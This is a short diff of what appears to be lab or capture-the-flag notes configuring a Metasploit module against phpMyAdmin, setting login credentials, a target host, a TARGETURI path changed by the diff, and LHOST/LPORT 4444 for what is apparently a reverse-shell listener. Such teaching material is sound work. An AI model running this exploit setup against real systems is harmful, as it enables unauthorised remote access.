@@ -123,7 +123,7 @@ show options
 set USERNAME gandalf
 set PASSWORD gandalfthewhite
 set RHOSTS 10.0.5.28
-set TARGETURI /phpmyadmin/index.php
+set TARGETURI /phpmyadmin/
 set LHOST 10.0.99.40 (do ip a in another terminal window, user wg0 address)
 set LPORT 4444
 show options
